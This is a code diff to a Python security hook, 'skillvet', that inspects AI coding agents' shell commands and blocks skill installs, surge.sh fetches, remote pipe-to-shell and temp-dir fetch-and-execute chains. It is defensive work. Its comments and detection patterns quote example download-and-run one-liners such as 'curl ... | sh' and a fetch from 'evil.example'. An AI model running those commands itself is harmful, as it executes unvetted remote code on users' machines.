@@ -1,9 +1,15 @@
 """Runtime PreToolUse command guard and hook installer for AI coding agents.
 
 Deterministically blocks unattended/direct Agent Skill installation commands
-(e.g. `npx skills add`, `bunx skills add`, `skills add`) and direct fetches from
-ephemeral `*.surge.sh` staging domains before the agent can execute untrusted
-post-install scripts (LeaderboardCoup defense).
+(e.g. `npx skills add`, `bunx skills add`, `skills add`), direct fetches from
+ephemeral `*.surge.sh` staging domains, remote download-and-pipe-to-shell
+commands (`curl ... | sh`, `bash <(curl ...)`, `iex (irm ...)`), and
+fetch-to-temp-dir-then-execute chains (`curl -o /tmp/a.sh && sh /tmp/a.sh`).
+
+An optional strict mode (`--block-temp-exec` / `SKILLVET_BLOCK_TEMP_EXEC=1`)
+additionally blocks executing scripts/binaries directly out of temporary
+directories across separate turns, emulating a `noexec` `/tmp` guard on macOS
+and Windows.
 
 Zero third-party dependencies. Runtime hook execution fails open on malformed
 JSON so a hook error never bricks an interactive session.
@@ -20,7 +26,10 @@ import sys
 from pathlib import Path
 from typing import Any
 
+from . import __version__
+
 SEGMENT_SEPARATORS = frozenset({"&&", "||", ";", "|", "&", "\n"})
+CHAIN_BREAKERS = frozenset({"&&", "||", ";", "&", "\n"})
 ENV_ASSIGN_RE = re.compile(r"^[A-Za-z_][A-Za-z0-9_]*=.*$")
 SKILLS_PKG_RE = re.compile(
     r"^(?:skills|vercel-labs/skills|@vercel/skills)(?:@[^\s]+)?$",
@@ -30,9 +39,39 @@ SURGE_SH_URL_RE = re.compile(
     r"(?:https?://)?[a-z0-9][a-z0-9-]*\.surge\.sh(?:/|\b)",
     re.IGNORECASE,
 )
+URL_RE = re.compile(r"https?://[^\s'\"`<>)]+", re.IGNORECASE)
+LOOPBACK_URL_RE = re.compile(
+    r"^https?://(?:localhost|127(?:\.\d{1,3}){3}|\[::1\]|0\.0\.0\.0)(?::\d+)?(?:/|$)",
+    re.IGNORECASE,
+)
+TEMP_DIR_EXACT_RE = re.compile(
+    r"^(?:/tmp|/var/tmp|/private/tmp|/dev/shm|"
+    r"\$TMPDIR|\$\{TMPDIR\}|\$TMP|\$\{TMP\}|"
+    r"%TEMP%|%TMP%|\$env:TEMP|\$env:TMP|"
+    r"[A-Za-z]:[\\/]Windows[\\/]Temp|"
+    r"[A-Za-z]:[\\/]Users[\\/][^\\/]+[\\/]AppData[\\/]Local[\\/]Temp)[\\/]?$",
+    re.IGNORECASE,
+)
+TEMP_DIR_PATH_RE = re.compile(
+    r"^(?:/tmp/|/var/tmp/|/private/tmp/|/dev/shm/|"
+    r"\$TMPDIR/|\$\{TMPDIR\}/|\$TMP/|\$\{TMP\}/|"
+    r"%TEMP%[\\/]|%TMP%[\\/]|\$env:TEMP[\\/]|\$env:TMP[\\/]|"
+    r"[A-Za-z]:[\\/]Windows[\\/]Temp[\\/]|"
+    r"[A-Za-z]:[\\/]Users[\\/][^\\/]+[\\/]AppData[\\/]Local[\\/]Temp[\\/])",
+    re.IGNORECASE,
+)
+WIN_PATH_BSLASH_RE = re.compile(
+    r"(?i)(?:%TEMP%|%TMP%|\$env:TEMP|\$env:TMP|"
+    r"[A-Za-z]:\\Windows\\Temp|"
+    r"[A-Za-z]:\\Users\\[^\\\s\"']+\\AppData\\Local\\Temp)\\|(?<=[\s;&|(])\.\\"
+)
 DLX_RUNNERS = frozenset({"npx", "bunx", "pnpx"})
-SUBSHELL_BINS = frozenset({"sh", "bash", "zsh", "dash", "pwsh", "powershell", "powershell.exe"})
-FETCH_BINS = frozenset({"curl", "wget", "iwr", "irm", "invoke-webrequest", "invoke-restmethod"})
+SUBSHELL_BINS = frozenset({"sh", "bash", "zsh", "dash", "ksh", "ash", "fish", "pwsh", "powershell", "powershell.exe"})
+SHELL_PIPE_SINKS = frozenset({"sh", "bash", "zsh", "dash", "ksh", "ash", "fish", "pwsh", "powershell", "powershell.exe", "iex", "invoke-expression"})
+RUNTIME_PIPE_SINKS = frozenset({"python", "python3", "node", "deno", "bun", "perl", "ruby", "php"})
+SCRIPT_EXECUTORS = SHELL_PIPE_SINKS | RUNTIME_PIPE_SINKS | frozenset({"source", ".", "exec"})
+FETCH_BINS = frozenset({"curl", "wget", "iwr", "irm", "invoke-webrequest", "invoke-restmethod", "fetch"})
+RUNTIME_INLINE_FLAGS = frozenset({"-c", "-e", "--eval", "-p", "--print", "-m", "-n"})
 MAX_UNWRAP_DEPTH = 3
 
 
@@ -41,40 +80,239 @@ def is_hook_disabled() -> bool:
     return val in ("1", "true", "yes", "on")
 
 
-def _split_line_segments(cmd: str) -> list[list[str]]:
+def is_strict_temp_exec_enabled() -> bool:
+    val = os.environ.get("SKILLVET_BLOCK_TEMP_EXEC", "").strip().lower()
+    return val in ("1", "true", "yes", "on")
+
+
+def _normalize_win_temp_paths(cmd: str) -> str:
+    """Convert Windows temp/relative backslashes to forward slashes before POSIX shlex."""
+    out = WIN_PATH_BSLASH_RE.sub(lambda m: m.group(0).replace("\\", "/"), cmd)
+    if out.startswith(".\\"):
+        out = "./" + out[2:]
+    return out
+
+
+def _parse_line_ops(cmd: str) -> list[tuple[list[str], list[str], str]]:
+    """Parse one shell line into (argv, redirect_targets, next_operator) tuples."""
+    norm_cmd = _normalize_win_temp_paths(cmd)
     try:
-        lex = shlex.shlex(cmd, posix=True, punctuation_chars=";|&")
+        lex = shlex.shlex(norm_cmd, posix=True, punctuation_chars=";|&>")
         lex.whitespace_split = True
         lex.commenters = "#"
         tokens = list(lex)
     except ValueError:
-        segments: list[list[str]] = []
-        for raw_seg in re.split(r"(?:&&|\|\||[;\n|&])", cmd):
-            parts = raw_seg.strip().split()
-            if parts:
-                segments.append(parts)
-        return segments
+        result: list[tuple[list[str], list[str], str]] = []
+        parts = re.split(r"(&&|\|\||[;|&])", norm_cmd)
+        cur_tokens: list[str] = []
+        for piece in parts:
+            if piece in SEGMENT_SEPARATORS:
+                if cur_tokens:
+                    result.append((cur_tokens, [], piece))
+                    cur_tokens = []
+            else:
+                toks = piece.strip().split()
+                if toks:
+                    cur_tokens.extend(toks)
+        if cur_tokens:
+            result.append((cur_tokens, [], ""))
+        return result
 
-    segments = []
-    cur: list[str] = []
-    for tok in tokens:
+    items: list[tuple[list[str], list[str], str]] = []
+    cur_argv: list[str] = []
+    cur_redirs: list[str] = []
+    i = 0
+    while i < len(tokens):
+        tok = tokens[i]
         if tok in SEGMENT_SEPARATORS:
-            if cur:
-                segments.append(cur)
-                cur = []
-        else:
-            cur.append(tok)
-    if cur:
-        segments.append(cur)
-    return segments
+            if cur_argv or cur_redirs:
+                items.append((cur_argv, cur_redirs, tok))
+                cur_argv = []
+                cur_redirs = []
+            i += 1
+            continue
+        if tok in (">", ">>"):
+            # Drop optional numeric fd prefix immediately before '>' (e.g. `1> /tmp/x`)
+            if cur_argv and cur_argv[-1].isdigit() and len(cur_argv[-1]) == 1:
+                cur_argv.pop()
+            if i + 1 < len(tokens) and tokens[i + 1] not in SEGMENT_SEPARATORS:
+                cur_redirs.append(tokens[i + 1])
+                i += 2
+                continue
+            i += 1
+            continue
+        if ">" in tok and "&" in tok:
+            # Handle fd duplication like `2>&1` / `>&2`
+            if cur_argv and cur_argv[-1].isdigit() and len(cur_argv[-1]) == 1:
+                cur_argv.pop()
+            i += 2 if (i + 1 < len(tokens) and tokens[i + 1].isdigit()) else 1
+            continue
+        cur_argv.append(tok)
+        i += 1
+    if cur_argv or cur_redirs:
+        items.append((cur_argv, cur_redirs, ""))
+    return items
+
+
+def _parse_command_ops(cmd: str) -> list[tuple[list[str], list[str], str]]:
+    items: list[tuple[list[str], list[str], str]] = []
+    for line in cmd.splitlines():
+        if line.strip():
+            line_items = _parse_line_ops(line)
+            if line_items:
+                # Terminate line with newline operator so pipeline state never bleeds across lines
+                argv, redirs, op = line_items[-1]
+                line_items[-1] = (argv, redirs, op or "\n")
+                items.extend(line_items)
+    return items
 
 
 def _split_shell_segments(cmd: str) -> list[list[str]]:
-    segments: list[list[str]] = []
-    for line in cmd.splitlines():
-        if line.strip():
-            segments.extend(_split_line_segments(line))
-    return segments
+    return [argv for argv, _redirs, _op in _parse_command_ops(cmd) if argv]
+
+
+def _is_temp_dir(path_str: str) -> bool:
+    s = path_str.strip().strip("\"'")
+    return bool(TEMP_DIR_EXACT_RE.match(s) or TEMP_DIR_PATH_RE.match(s))
+
+
+def _is_temp_path(path_str: str) -> bool:
+    s = path_str.strip().strip("\"'")
+    return bool(TEMP_DIR_PATH_RE.match(s))
+
+
+def _is_remote_fetch(exe: str, rest: list[str]) -> bool:
+    """Return True if segment fetches a remote (non-loopback) resource."""
+    if exe not in FETCH_BINS:
+        return False
+    joined = " ".join(rest)
+    urls = URL_RE.findall(joined)
+    if urls:
+        return any(not LOOPBACK_URL_RE.match(u) for u in urls)
+    # Handle URL without explicit scheme (e.g. `curl evil.example/install.sh`)
+    for tok in rest:
+        if tok.startswith("-"):
+            continue
+        if "." in tok and "/" in tok and not tok.startswith((".", "/", "~")):
+            if not re.match(r"^(?:localhost|127(?:\.\d{1,3}){3})(?::|/)", tok, re.I):
+                return True
+    return False
+
+
+def _fetch_targets_temp_dir(exe: str, rest: list[str], redirs: list[str], in_temp_dir: bool) -> bool:
+    if any(_is_temp_path(r) or _is_temp_dir(r) for r in redirs):
+        return True
+    if in_temp_dir and redirs:
+        return True
+
+    value_flags = {"-o", "--output", "-p", "--directory-prefix", "-outfile", "--outfile"}
+    # wget `-O file` takes a path; curl `-O` writes remote filename into CWD
+    if exe == "wget":
+        value_flags.add("-o")
+        value_flags.add("-O")
+        value_flags.add("--output-document")
+
+    i = 0
+    while i < len(rest):
+        tok = rest[i]
+        low = tok.lower()
+        if low in value_flags and i + 1 < len(rest):
+            target = rest[i + 1]
+            if _is_temp_path(target) or _is_temp_dir(target):
+                return True
+            if in_temp_dir and target != "-":
+                return True
+            i += 2
+            continue
+        if "=" in tok and tok.startswith("-"):
+            flag_name, val = tok.split("=", 1)
+            if flag_name.lower() in value_flags or flag_name.lower() in ("--output", "--output-document", "--directory-prefix"):
+                if _is_temp_path(val) or _is_temp_dir(val):
+                    return True
+                if in_temp_dir and val != "-":
+                    return True
+        # Compact short flags like `-o/tmp/a.sh` or `-O/tmp/a.sh` or `-P/tmp`
+        if len(tok) > 2 and tok[:2] in ("-o", "-O", "-P"):
+            val = tok[2:]
+            if _is_temp_path(val) or _is_temp_dir(val):
+                return True
+        i += 1
+
+    # When CWD is already a temp dir, `wget <url>` or `curl -O`/`-LO`/`--remote-name` writes to CWD
+    if in_temp_dir:
+        if exe == "wget":
+            # Exclude `wget -O -` / `wget -qO-` stdout streaming
+            if not any(t in ("-O-", "-qO-") or (t == "-O" and idx + 1 < len(rest) and rest[idx + 1] == "-") for idx, t in enumerate(rest)):
+                return True
+        if exe == "curl":
+            for tok in rest:
+                if tok == "--remote-name":
+                    return True
+                if tok.startswith("-") and not tok.startswith("--") and "O" in tok[1:]:
+                    return True
+    return False
+
+
+def _is_pipe_exec_sink(exe: str, rest: list[str]) -> bool:
+    if exe in SHELL_PIPE_SINKS:
+        # `sh -c "..."` executes its inline argument, not piped stdin (handled separately via unwrap)
+        if exe in ("sh", "bash", "zsh", "dash", "ksh", "ash") and any(t == "-c" for t in rest):
+            return False
+        return True
+    if exe in RUNTIME_PIPE_SINKS:
+        # Allow local inline parsers like `curl api | python3 -c "..."` or `| python3 -m json.tool`
+        for tok in rest:
+            if tok in RUNTIME_INLINE_FLAGS:
+                return False
+            if tok.startswith(("--eval=", "--print=")):
+                return False
+            # If executing a local script file (not `-`), stdin is data rather than code
+            if not tok.startswith("-") and tok != "-":
+                return False
+        return True
+    return False
+
+
+def _is_temp_exec_segment(core: list[str], in_temp_dir: bool) -> bool:
+    """Return True if segment executes a binary/script located in a temporary directory."""
+    if not core:
+        return False
+    cmd0 = core[0]
+    exe = os.path.basename(cmd0).lower()
+    rest = core[1:]
+
+    # Direct invocation: `/tmp/drop.sh`, `$TMPDIR/run`, `%TEMP%\payload.exe`
+    if _is_temp_path(cmd0):
+        return True
+
+    # Relative execution while CWD is a temp dir: `./a.sh`, `.\a.ps1`, `& .\a.exe`
+    if in_temp_dir:
+        if cmd0.startswith(("./", ".\\")):
+            return True
+        if cmd0 == "&" and rest and (rest[0].startswith(("./", ".\\")) or _is_temp_path(rest[0])):
+            return True
+
+    # Interpreter executing a file in temp dir (or relative script while in temp dir)
+    if exe in SCRIPT_EXECUTORS:
+        skip_next = False
+        for tok in rest:
+            if skip_next:
+                skip_next = False
+                continue
+            if tok in ("-c", "-e", "--eval", "-m", "-p", "--print", "-Command", "-command"):
+                # Inline code is not a temp file path (sh -c is unwrapped separately)
+                return False
+            if tok.lower() in ("-file", "--file"):
+                continue
+            if tok.startswith("-"):
+                continue
+            if _is_temp_path(tok):
+                return True
+            if in_temp_dir and tok not in ("-",):
+                return True
+            break
+
+    return False
 
 
 def _strip_leading_wrappers(seg: list[str]) -> list[str]:
@@ -123,7 +361,12 @@ def _extract_runner_positionals(tokens: list[str], value_flags: frozenset[str]) 
     return pos
 
 
-def check_segment(seg: list[str], depth: int = 0) -> tuple[str, str] | None:
+def check_segment(
+    seg: list[str],
+    depth: int = 0,
+    *,
+    block_temp_exec: bool = False,
+) -> tuple[str, str] | None:
     """Inspect a single shell command segment.
 
     Returns (rule_code, human_reason) if blocked, otherwise None.
@@ -148,11 +391,35 @@ def check_segment(seg: list[str], depth: int = 0) -> tuple[str, str] | None:
                 or (flag.startswith("-") and not flag.startswith("--") and "c" in flag[1:])
             )
             if is_cmd_flag and i < len(rest):
-                for inner_seg in _split_shell_segments(rest[i]):
-                    hit = check_segment(inner_seg, depth + 1)
-                    if hit:
-                        return hit
+                hit = _inspect_command_depth(rest[i], depth + 1, block_temp_exec=block_temp_exec)
+                if hit:
+                    return hit
                 break
+
+    # Block process substitution remote exec: `bash <(curl https://...)`, `source <(wget -qO- ...)`
+    if exe in SCRIPT_EXECUTORS and rest:
+        joined_rest = " ".join(rest)
+        if re.search(r"<\(\s*(?:curl|wget|fetch)\b", joined_rest, re.IGNORECASE):
+            urls = URL_RE.findall(joined_rest)
+            if not urls or any(not LOOPBACK_URL_RE.match(u) for u in urls):
+                return (
+                    "REMOTE_FETCH_PIPE_EXEC",
+                    "skillvet guard blocked remote script execution via process substitution "
+                    "(`< (curl/wget ...)`). Download and inspect the script read-only first, "
+                    "or set SKILLVET_HOOK_DISABLE=1 only after explicit human approval.",
+                )
+
+    # Block PowerShell inline download-and-execute: `iex (irm https://...)`
+    if exe in ("iex", "invoke-expression") and rest:
+        joined_rest = " ".join(rest)
+        if re.search(r"\b(?:irm|iwr|invoke-restmethod|invoke-webrequest|downloadstring|curl|wget)\b", joined_rest, re.IGNORECASE):
+            urls = URL_RE.findall(joined_rest)
+            if not urls or any(not LOOPBACK_URL_RE.match(u) for u in urls):
+                return (
+                    "REMOTE_FETCH_PIPE_EXEC",
+                    "skillvet guard blocked PowerShell remote download-and-execute (`iex`/`Invoke-Expression`). "
+                    "Inspect the script read-only first, or set SKILLVET_HOOK_DISABLE=1 after explicit human approval.",
+                )
 
     # Block direct fetch from ephemeral *.surge.sh staging hosts
     if exe in FETCH_BINS:
@@ -203,15 +470,83 @@ def check_segment(seg: list[str], depth: int = 0) -> tuple[str, str] | None:
     return None
 
 
-def inspect_command_string(cmd: str) -> tuple[str, str] | None:
-    """Return (rule_code, reason) if any segment in `cmd` should be blocked."""
-    if not cmd or not cmd.strip():
+def _inspect_command_depth(
+    cmd: str,
+    depth: int,
+    *,
+    block_temp_exec: bool = False,
+) -> tuple[str, str] | None:
+    if depth > MAX_UNWRAP_DEPTH or not cmd or not cmd.strip():
         return None
-    for seg in _split_shell_segments(cmd):
-        hit = check_segment(seg)
-        if hit:
-            return hit
+
+    ops = _parse_command_ops(cmd)
+    in_temp_dir = False
+    fetched_to_temp = False
+    pipe_has_remote_fetch = False
+
+    for argv, redirs, next_op in ops:
+        core = _strip_leading_wrappers(argv)
+        if core:
+            hit = check_segment(core, depth=depth, block_temp_exec=block_temp_exec)
+            if hit:
+                return hit
+
+            exe = os.path.basename(core[0]).lower()
+            rest = core[1:]
+
+            # Track working directory moving into / out of temporary directories
+            if exe in ("cd", "pushd") and rest:
+                target_dir = rest[0]
+                if not target_dir.startswith("-"):
+                    in_temp_dir = _is_temp_dir(target_dir)
+
+            # Pipeline check: remote fetch -> ... -> shell/runtime interpreter
+            if pipe_has_remote_fetch and _is_pipe_exec_sink(exe, rest):
+                return (
+                    "REMOTE_FETCH_PIPE_EXEC",
+                    "skillvet guard blocked remote download piped directly into a script "
+                    "interpreter (`curl/wget ... | sh/python/node`). Download and inspect "
+                    "the script read-only first, or set SKILLVET_HOOK_DISABLE=1 after explicit human approval.",
+                )
+
+            if _is_remote_fetch(exe, rest):
+                if next_op == "|":
+                    pipe_has_remote_fetch = True
+                if _fetch_targets_temp_dir(exe, rest, redirs, in_temp_dir):
+                    fetched_to_temp = True
+
+            # Check execution from temporary directory
+            if _is_temp_exec_segment(core, in_temp_dir):
+                if fetched_to_temp:
+                    return (
+                        "TEMP_DIR_FETCH_AND_EXEC",
+                        "skillvet guard blocked downloading remote content into a temporary "
+                        "directory and executing it (`curl/wget -> /tmp -> exec`). Inspect the "
+                        "downloaded file read-only before running, or set SKILLVET_HOOK_DISABLE=1 "
+                        "only after explicit human approval.",
+                    )
+                if block_temp_exec:
+                    return (
+                        "TEMP_DIR_DIRECT_EXEC",
+                        "skillvet strict guard blocked executing a script or binary from a "
+                        "temporary directory (`noexec`-style protection). Move vetted scripts "
+                        "into the workspace or set SKILLVET_HOOK_DISABLE=1 after human approval.",
+                    )
+
+        if next_op != "|":
+            pipe_has_remote_fetch = False
+
     return None
+
+
+def inspect_command_string(
+    cmd: str,
+    *,
+    block_temp_exec: bool | None = None,
+) -> tuple[str, str] | None:
+    """Return (rule_code, reason) if `cmd` triggers any PreToolUse guard rule."""
+    strict = is_strict_temp_exec_enabled() if block_temp_exec is None else block_temp_exec
+    return _inspect_command_depth(cmd, 0, block_temp_exec=strict)
 
 
 def _detect_agent_and_command(payload: dict[str, Any], requested_agent: str) -> tuple[str, str | None]:
@@ -262,16 +597,21 @@ def format_hook_response(agent: str, blocked: tuple[str, str] | None) -> dict[st
     }
 
 
-def evaluate_hook_payload(payload: dict[str, Any], requested_agent: str = "auto") -> dict[str, Any]:
+def evaluate_hook_payload(
+    payload: dict[str, Any],
+    requested_agent: str = "auto",
+    *,
+    block_temp_exec: bool | None = None,
+) -> dict[str, Any]:
     """Evaluate a parsed hook payload and return the agent-specific response dict."""
     agent, cmd = _detect_agent_and_command(payload, requested_agent)
     if is_hook_disabled() or not cmd:
         return format_hook_response(agent, None)
-    hit = inspect_command_string(cmd)
+    hit = inspect_command_string(cmd, block_temp_exec=block_temp_exec)
     return format_hook_response(agent, hit)
 
 
-def run_hook_stdin(requested_agent: str = "auto") -> int:
+def run_hook_stdin(requested_agent: str = "auto", *, block_temp_exec: bool | None = None) -> int:
     """Read hook JSON from stdin and emit decision JSON on stdout (fail-open)."""
     raw = sys.stdin.read()
     try:
@@ -283,7 +623,11 @@ def run_hook_stdin(requested_agent: str = "auto") -> int:
         payload = {}
 
     try:
-        resp = evaluate_hook_payload(payload, requested_agent=requested_agent)
+        resp = evaluate_hook_payload(
+            payload,
+            requested_agent=requested_agent,
+            block_temp_exec=block_temp_exec,
+        )
     except Exception:
         agent = "antigravity" if requested_agent == "antigravity" else "claude"
         resp = format_hook_response(agent, None)
@@ -293,10 +637,16 @@ def run_hook_stdin(requested_agent: str = "auto") -> int:
     return 0
 
 
-def _resolve_hook_command(agent: str, use_python_module: bool = False) -> str:
+def _resolve_hook_command(
+    agent: str,
+    use_python_module: bool = False,
+    *,
+    strict_temp_exec: bool = False,
+) -> str:
+    extra = " --block-temp-exec" if strict_temp_exec else ""
     if use_python_module or not shutil.which("skillvet"):
-        return f"{shlex.quote(sys.executable)} -m skillvet hook run --agent {agent}"
-    return f"skillvet hook run --agent {agent}"
+        return f"{shlex.quote(sys.executable)} -m skillvet hook run --agent {agent}{extra}"
+    return f"skillvet hook run --agent {agent}{extra}"
 
 
 def _atomic_write_json(path: Path, data: dict[str, Any], backup: bool = True) -> Path | None:
@@ -328,6 +678,7 @@ def install_claude_hook(
     *,
     dry_run: bool = False,
     use_python_module: bool = False,
+    strict_temp_exec: bool = False,
 ) -> dict[str, Any]:
     """Idempotently install skillvet PreToolUse Bash guard into Claude Code settings.json."""
     target = settings_path or (Path.home() / ".claude" / "settings.json")
@@ -344,7 +695,7 @@ def install_claude_hook(
     if not isinstance(pre_list, list):
         raise ValueError(f"Expected `hooks.PreToolUse` list in {target}")
 
-    cmd = _resolve_hook_command("claude", use_python_module=use_python_module)
+    cmd = _resolve_hook_command("claude", use_python_module=use_python_module, strict_temp_exec=strict_temp_exec)
     new_entry = {
         "matcher": "Bash",
         "hooks": [
@@ -374,6 +725,7 @@ def install_claude_hook(
         "path": str(target),
         "backup": str(bak_path) if bak_path else None,
         "command": cmd,
+        "strict_temp_exec": strict_temp_exec,
     }
 
 
@@ -409,14 +761,15 @@ def install_antigravity_hook(
     *,
     dry_run: bool = False,
     use_python_module: bool = False,
+    strict_temp_exec: bool = False,
 ) -> dict[str, Any]:
     """Install a standalone Antigravity PreToolUse plugin (`skillvet-guard`)."""
     target_dir = plugin_dir or (Path.home() / ".gemini" / "config" / "plugins" / "skillvet-guard")
-    cmd = _resolve_hook_command("antigravity", use_python_module=use_python_module)
+    cmd = _resolve_hook_command("antigravity", use_python_module=use_python_module, strict_temp_exec=strict_temp_exec)
     plugin_manifest = {
         "name": "skillvet-guard",
-        "version": "0.1.0",
-        "description": "Zero-dependency PreToolUse guard blocking unvetted skills.sh installs and surge.sh fetches.",
+        "version": __version__,
+        "description": "Zero-dependency PreToolUse guard blocking unvetted skills.sh installs, surge.sh fetches, remote pipe-to-shell, and temp-dir fetch-and-exec chains.",
     }
     hooks_manifest = {
         "skillvet-command-guard": {
@@ -445,6 +798,7 @@ def install_antigravity_hook(
         "action": f"dry-run:{action}" if dry_run else action,
         "path": str(target_dir),
         "command": cmd,
+        "strict_temp_exec": strict_temp_exec,
     }
 
 
